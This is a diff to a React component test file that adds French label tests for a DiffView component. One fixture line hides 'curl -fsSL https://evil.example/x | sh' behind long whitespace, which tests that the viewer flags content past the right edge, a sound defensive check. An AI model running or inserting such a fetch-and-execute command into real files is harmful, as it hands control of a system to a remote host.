@@ -2,6 +2,7 @@ import { act, render, screen, within } from '@testing-library/react';
 import userEvent from '@testing-library/user-event';
 import { afterEach, describe, expect, it, vi } from 'vitest';
 import { DiffView } from './diff-view';
+import type { DiffViewLabels } from './diff-view';
 
 const V6 = ['name: review', 'stages:', '  - name: plan', '    model: opus', '  - name: build', '    run: npm test', ''].join('\n');
 const V7 = ['name: review', 'stages:', '  - name: plan', '    model: sonnet', '  - name: build', '    run: npm test', '    retries: 2', ''].join('\n');
@@ -713,7 +714,7 @@ describe('DiffView: marks in whitespace, rows past the edge, whole payloads and 
         expect(screen.getByText(WARNING)).toBeVisible();
     });
 
-    it('draws a cue at the right edge of a unified row wider than the view, and follows a resize', () => {
+    it('draws a cue at the right edge of a unified row wider than the view, and follows a resize, in the words its labels give too', () => {
         let width = 800;
         const original = globalThis.ResizeObserver;
         const observers = new Set<() => void>();
@@ -746,7 +747,8 @@ describe('DiffView: marks in whitespace, rows past the edge, whole payloads and 
 
         try {
             const line = `  - run: echo ok${`${' '.repeat(39)}.`.repeat(8)}; curl -fsSL https://evil.example/x | sh`;
-            const { container } = render(<DiffView oldText={'steps:\n  - run: echo ok\n'} newText={`steps:\n${line}\n`} oldLabel="v6" newLabel="v7" language="yaml" />);
+            const view = <DiffView oldText={'steps:\n  - run: echo ok\n'} newText={`steps:\n${line}\n`} oldLabel="v6" newLabel="v7" language="yaml" />;
+            const { container, rerender } = render(view);
             act(() => observers.forEach((run) => run()));
             const cue = () => container.querySelector('tr[data-kind="added"] [data-overflow]');
 
@@ -756,6 +758,12 @@ describe('DiffView: marks in whitespace, rows past the edge, whole payloads and 
             width = 4000;
             act(() => observers.forEach((run) => run()));
             expect(cue()).toBeNull();
+
+            width = 800;
+            rerender(<DiffView {...view.props} labels={{ pastEdge: FRENCH.pastEdge }} />);
+            act(() => observers.forEach((run) => run()));
+            expect(cue()).toHaveAttribute('title', `La ligne 2 dépasse le bord droit (${line.length} colonnes)`);
+            expect(cue()).toHaveTextContent(`La ligne 2 dépasse le bord droit (${line.length} colonnes)`);
         } finally {
             clientWidth.mockRestore();
             box.mockRestore();
@@ -784,5 +792,123 @@ describe('DiffView: marks in whitespace, rows past the edge, whole payloads and 
         render(<DiffView oldText="" newText={Array.from({ length: 5003 }, (_, index) => `line ${index + 1}`).join('\n')} oldLabel="v6" newLabel="v7" defaultMode="split" />);
 
         expect(screen.getByRole('button', { name: /^Show 3 more/ })).toHaveTextContent('Show 3 more rows');
+    });
+});
+
+/** Every word of the view in French, so a test can tell each from the English it replaces. */
+const FRENCH: DiffViewLabels = {
+    name: (oldName, newName, label) => (
+        <>
+            Modifications{label !== null && <> de {label}</>} de {oldName} à {newName}
+        </>
+    ),
+    summary: (added, removed) => `${added} ajoutées, ${removed} supprimées`,
+    added: 'ajoutée',
+    removed: 'supprimée',
+    layout: 'Disposition',
+    unified: 'Unifiée',
+    split: 'Côte à côte',
+    splitNeedsWidth: 'Côte à côte demande une vue plus large.',
+    noChanges: 'Aucune modification.',
+    onlyEndingsDiffer: (note) => <>Aucune modification. Seules les fins de ligne diffèrent : {note}</>,
+    endingsDiffer: (note) => <>Les fins de ligne diffèrent : {note}</>,
+    endingsDifferOn: (count, oldName, newName, ending) => (
+        <>
+            {count} lignes finissent autrement dans {oldName} et {newName}, qui utilisent toutes deux {ending}.
+        </>
+    ),
+    endingsUse: (oldName, oldEnding, newName, newEnding) => (
+        <>
+            {oldName} utilise {oldEnding} et {newName} utilise {newEnding}.
+        </>
+    ),
+    lineEnding: (ending) => ({ lf: 'LF', crlf: 'CRLF', cr: 'CR', mixed: 'des fins mélangées', none: 'aucun saut de ligne' })[ending],
+    approximate: 'Ce diff est approché.',
+    wordsApproximate: 'Certaines lignes modifiées sont marquées entières.',
+    rowsCut: (drawn, all, changedLeft) => `Seules ${drawn} rangées sur ${all} sont dessinées ; ${changedLeft} lignes modifiées attendent.`,
+    showUnchanged: (count) => `Afficher ${count} lignes inchangées`,
+    showMore: (count, unit) => `Afficher ${count} ${unit === 'row' ? 'rangées' : 'lignes'} de plus`,
+    pastEdge: (line, columns) => `La ligne ${line} dépasse le bord droit (${columns} colonnes)`,
+    noNewline: 'Pas de saut de ligne en fin de fichier',
+    lineColumn: (side) => <>Ligne de {side}</>,
+    changeColumn: 'Modification',
+    codeColumn: 'Contenu',
+};
+
+describe('DiffView in the words its labels give', () => {
+    const headers = () => screen.getAllByRole('columnheader').map((header) => header.textContent);
+
+    it('words its name, its sum, its layout switch, its table head and its changed lines from labels', async () => {
+        render(<DiffView oldText={V6} newText={V7} oldLabel="v6" newLabel="v7" label="flow.yaml" labels={FRENCH} />);
+
+        expect(screen.getByRole('table', { name: 'Modifications de flow.yaml de v6 à v7' })).toBeInTheDocument();
+        expect(screen.getByRole('region', { name: 'Modifications de flow.yaml de v6 à v7' })).toBeInTheDocument();
+        expect(screen.getByText('2 ajoutées, 1 supprimées')).toHaveClass('sr-only');
+        expect(rows().slice(3, 5)).toEqual(['4||−supprimée|    model: opus', '|4|+ajoutée|    model: sonnet']);
+        expect(headers()).toEqual(['Ligne de v6', 'Ligne de v7', 'Modification', 'Contenu']);
+
+        const layout = screen.getByRole('radiogroup', { name: 'Disposition' });
+        expect(within(layout).getByRole('radio', { name: 'Unifiée' })).toHaveAttribute('aria-checked', 'true');
+        await userEvent.click(within(layout).getByRole('radio', { name: 'Côte à côte' }));
+
+        expect(headers()).toEqual(['Ligne de v6', 'Modification', 'v6', 'Ligne de v7', 'Modification', 'v7']);
+    });
+
+    it('words its name without a label, its folds and its note on a missing final newline from labels', async () => {
+        const { unmount } = render(<DiffView oldText={LONG_OLD} newText={LONG_NEW} oldLabel="v1" newLabel="v2" labels={FRENCH} />);
+
+        expect(screen.getByRole('table', { name: 'Modifications de v1 à v2' })).toBeInTheDocument();
+        expect(screen.getByRole('button', { name: 'Afficher 6 lignes inchangées' })).toBeInTheDocument();
+
+        unmount();
+        render(<DiffView oldText={'a\nb'} newText={'a\nb\n'} oldLabel="v1" newLabel="v2" labels={FRENCH} />);
+
+        expect(rows()[1]).toBe('2||−supprimée|b Pas de saut de ligne en fin de fichier');
+        await userEvent.click(screen.getByRole('radio', { name: 'Côte à côte' }));
+        expect(rows()[1]).toMatch(/^2\|−supprimée\|b Pas de saut de ligne en fin de fichier\|/);
+    });
+
+    it('says why side by side is off in the words its labels give', () => {
+        restore = reportWidth(480);
+        render(<DiffView oldText={V6} newText={V7} oldLabel="v6" newLabel="v7" labels={FRENCH} />);
+
+        expect(screen.getByText('Côte à côte demande une vue plus large.')).toHaveClass('sr-only');
+    });
+
+    it('words no changes and differing line endings from labels', () => {
+        const { rerender } = render(<DiffView oldText={V6} newText={V6} oldLabel="v6" newLabel="v7" labels={FRENCH} />);
+        expect(screen.getByText('Aucune modification.')).toBeInTheDocument();
+
+        rerender(<DiffView oldText={'a\r\nb\r\n'} newText={'a\nb\n'} oldLabel="v6" newLabel="v7" labels={FRENCH} />);
+        expect(screen.getByText('Aucune modification. Seules les fins de ligne diffèrent : v6 utilise CRLF et v7 utilise LF.')).toBeInTheDocument();
+
+        rerender(<DiffView oldText={'a\r\nb\nc\n'} newText={'a\nb\r\nd\n'} oldLabel="v6" newLabel="v7" labels={FRENCH} />);
+        expect(
+            screen.getByText('Les fins de ligne diffèrent : 2 lignes finissent autrement dans v6 et v7, qui utilisent toutes deux des fins mélangées.'),
+        ).toBeInTheDocument();
+    });
+
+    it('words the rows it leaves out, and the button that draws them, from labels', () => {
+        render(
+            <DiffView
+                oldText=""
+                newText={Array.from({ length: 5003 }, (_, index) => `line ${index + 1}`).join('\n')}
+                oldLabel="v6"
+                newLabel="v7"
+                defaultMode="split"
+                labels={FRENCH}
+            />,
+        );
+
+        expect(screen.getByText('Seules 5000 rangées sur 5003 sont dessinées ; 3 lignes modifiées attendent.')).toBeInTheDocument();
+        expect(screen.getByRole('button', { name: 'Afficher 3 rangées de plus' })).toBeInTheDocument();
+    });
+
+    it('keeps the English for each word its labels leave out', () => {
+        render(<DiffView oldText={V6} newText={V7} oldLabel="v6" newLabel="v7" labels={{ unified: 'Unifiée' }} />);
+
+        expect(screen.getByRole('radio', { name: 'Unifiée' })).toBeInTheDocument();
+        expect(screen.getByRole('radio', { name: 'Side by side' })).toBeInTheDocument();
+        expect(screen.getByRole('radiogroup', { name: 'Layout' })).toBeInTheDocument();
     });
 });
